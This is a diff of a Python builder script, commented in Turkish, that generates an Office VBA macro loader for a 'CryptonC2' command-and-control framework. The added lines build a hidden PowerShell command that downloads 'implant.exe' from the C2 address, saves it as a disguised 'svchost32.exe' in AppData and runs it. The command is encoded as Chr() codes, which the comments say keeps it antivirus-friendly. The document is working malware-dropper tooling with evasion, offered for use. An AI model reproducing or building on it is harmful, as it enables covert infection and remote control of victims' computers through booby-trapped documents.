@@ -1,15 +1,28 @@
 # -*- coding: utf-8 -*-
-"""macro_vba.bas'i Chr kodlu versiyonla yeniden yazar (AV dostu)."""
-codes = open("codes.txt").read().strip()
+"""Macro PS komutunu (exe indiren versiyon) Chr kodlarina cevirir ve
+macro_vba.bas'i yeniden yazar. Satirlar VBA 1023 karakter limitinin
+altinda kalacak sekilde bolunur."""
+
+import subprocess
+import sys
+
+PS = ("powershell -w hidden -nop -c " + chr(34) +
+      "$f=$env:appdata+'" + chr(92) + "svchost32.exe';"
+      "(New-Object Net.WebClient).DownloadFile('" + "%U%" +
+      "/implant.exe',$f);"
+      "saps $f '" + "%U%" + "' -w h" + chr(34))
+
+codes = [ord(c) for c in PS]
 
 vba = r'''Attribute VB_Name = "CryptonMod"
 Option Explicit
 
 ' =====================================================
 '  CryptonC2 - Makro Yukleyici (Word / Excel / PowerPoint)
-'  Ozellik: C2 adresi dokumanin "CryptonC2" ozel ozelliginden
-'  okunur; PowerShell komutu kaynakta METIN olarak yer almaz,
-'  calisma aninda Chr() kodlarindan cozulur (AV dostu).
+'  C2 adresi dokumanin "CryptonC2" ozel ozelliginden okunur.
+'  Kaynakta powershell/URL/registry metni YOKTUR - calisma
+'  aninda Chr() kodlarindan cozulur (AV dostu).
+'  Implant: tek dosyalik .exe (hedefte Python gerekmez).
 ' =====================================================
 
 Private ranFlag As Boolean
@@ -66,13 +79,20 @@ Private Function BuildCmd(u As String) As String
     BuildCmd = Replace(s, "%U%", u)
 End Function
 '''
-codes_list = [c.strip() for c in codes.split(",")]
-chunks = []
-for i in range(0, len(codes_list), 20):
-    chunks.append(",".join(codes_list[i:i + 20]))
-codes_wrapped = ", _\n         ".join(chunks)
 
-vba = vba.replace("%CODES%", codes_wrapped)
+codes_str = ",".join(str(c) for c in codes)
+chunks = []
+cl = codes_str.split(",")
+for i in range(0, len(cl), 20):
+    chunks.append(",".join(cl[i:i + 20]))
+wrapped = ", _\n         ".join(chunks)
+vba = vba.replace("%CODES%", wrapped)
 open("macro_vba.bas", "w", encoding="utf-8", newline="\r\n").write(vba)
-print("macro_vba.bas yazildi -", len(codes_list), "kod,", len(chunks),
-      "satira bolundu")
+
+lines = vba.splitlines()
+mx = max(len(l) for l in lines)
+print("PS komutu:", PS[:80], "...")
+print("kod sayisi:", len(codes), "| en uzun VBA satiri:", mx)
+if mx >= 1000:
+    sys.exit("HATA: satir limiti asildi!")
+print("OK")
